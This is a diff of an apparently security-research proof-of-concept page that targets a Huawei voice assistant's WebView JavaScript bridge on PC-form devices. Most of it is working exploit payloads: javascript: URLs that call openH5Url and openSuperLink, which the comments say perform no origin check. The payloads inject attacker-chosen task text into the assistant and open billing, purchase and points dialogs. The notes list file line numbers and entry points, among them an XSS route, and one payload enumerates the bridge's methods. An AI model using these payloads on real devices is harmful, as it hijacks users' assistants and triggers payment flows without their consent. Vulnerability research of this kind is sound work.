@@ -46,11 +46,13 @@
 <a id="c6" href="#" class="key">C6 后台方案（全自动）</a>
 <a id="c7" href="#">C7 仅验证 HalfPage 创建</a>
 
-<h3>E PC 侧分支（需 PC 形态设备）</h3>
+<h3>E PC 侧分支（需 PC 形态设备 + 特定入口）</h3>
 <p class="note">
-  <code>jumpLogic</code> 的 PC 专属分支<b>不受 <code>FloatScreenMgt</code> 状态门控</b>：<br>
-  <code>task</code> 分支直接 <code>vaEmitter.post(PC_TASK_LAUNCH, {text: 攻击者控制})</code>；<br>
-  <code>cashierpage</code> / <code>aipurchasepage</code> / <code>aipointspage</code> 拉起支付/购买/积分弹窗。<br>
+  <b>桥方法名不同</b>：PC 侧 <code>_localWebNative</code> 无 <code>openH5UrlByHwBrowser</code>，等价方法是
+  <code>openH5Url(superLink, startmode)</code>（<code>PcWebPageMainArea.ets:1911-1915</code>，<b>无来源校验</b>，与手机侧实现完全相同）。<br>
+  <b>入口限制</b>：<code>VoicePcFreeAbility</code> 的 deeplink 需 <code>callerBundleName === com.huawei.hmos.myhuawei</code>
+  （<code>VoicePcFreeAbility.ets:1641-1680</code>）—— <b>浏览器 deeplink 不满足，拉起后退出</b>。<br>
+  可用入口：① <code>PCAgentTaskAbility</code>（mirror build）② 从「我的华为」触发 ③ PC 侧 WebView 内的 XSS。<br>
   <b>测试设备</b>：<code>7QB0126123001300</code>（2in1 PC 形态）
 </p>
 <a id="e1" href="#" class="key">E1 task 文本注入</a>
@@ -58,6 +60,8 @@
 <a id="e3" href="#">E3 cashierpage 权益弹窗</a>
 <a id="e4" href="#">E4 aipurchasepage 购买弹窗</a>
 <a id="e5" href="#">E5 aipointspage 积分弹窗</a>
+<a id="e6" href="#">E6 openSuperLink 变体</a>
+<a id="e7" href="#">E7 桥方法探测</a>
 
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
@@ -212,36 +216,47 @@ T.c7 = 'javascript:document.write(111);'
 });
 
 // ===== E PC 侧分支（不受 FloatScreenMgt 状态门控）=====
-// 拼接结果：superlink://vassistant?&h5=<superLink>&pop=false&startmode=<startmode>
+// PC 侧桥方法：openH5Url(superLink, startmode) —— PcWebPageMainArea.ets:1911-1915
+//   实现：processSuperLink('', `superlink://vassistant?&h5=${superLink}&pop=false&startmode=${startmode}`, ctx)
+//   ❌ 无来源校验（与手机侧 openH5UrlByHwBrowser 完全相同）
+// PC 侧 openSuperLink(superLink) —— PcWebPageMainArea.ets:1917-1920（❌ 无校验）
+//                             —— PcWebPageOnly.ets:752-758（✅ 有 isInWhiteList 校验）
 // URLParams.get('startmode') 返回第一个匹配值 → superLink 中的 startmode 优先
-// 条件：params.get('h5') 为空（跳过第一个 if 分支）+ DeviceUtils.isPc()
 
 // E1 🔴 task 分支：vaEmitter.post(PC_TASK_LAUNCH, {text: 攻击者控制})
 T.e1 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + 'window._localWebNative.openH5Url('
   + codes('&startmode=task&text=打开设置') + ',' + codes('cct') + ')';
 
 // E2 task 变体：更明显的文本（便于观察 PC 工作台行为）
 T.e2 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + 'window._localWebNative.openH5Url('
   + codes('&startmode=task&text=现在几点') + ',' + codes('cct') + ')';
 
 // E3 cashierpage：拉起权益/支付弹窗（AppStorage showBilling = true）
 T.e3 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + 'window._localWebNative.openH5Url('
   + codes('&startmode=cashierpage') + ',' + codes('cct') + ')';
 
 // E4 aipurchasepage：拉起购买弹窗（AppStorage showAIPurchase = true）
 T.e4 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + 'window._localWebNative.openH5Url('
   + codes('&startmode=aipurchasepage') + ',' + codes('cct') + ')';
 
 // E5 aipointspage：拉起积分弹窗（AppStorage showAIPoints = true）
 T.e5 = 'javascript:document.write(111);'
-  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + 'window._localWebNative.openH5Url('
   + codes('&startmode=aipointspage') + ',' + codes('cct') + ')';
 
-['e1', 'e2', 'e3', 'e4', 'e5'].forEach(function (k) {
+// E6 openSuperLink 变体（PcWebPageMainArea.ets:1917，无校验，传完整 superlink）
+T.e6 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openSuperLink('
+  + codes('superlink://vassistant?startmode=task&text=打开设置') + ')';
+
+// E7 桥方法探测（确认 PC 侧可用方法）
+T.e7 = 'javascript:document.write(Object.getOwnPropertyNames(window._localWebNative).join(1))';
+
+['e1', 'e2', 'e3', 'e4', 'e5', 'e6', 'e7'].forEach(function (k) {
   var el = document.getElementById(k);
   if (el) { el.href = dl(h5(T[k])); }
 });
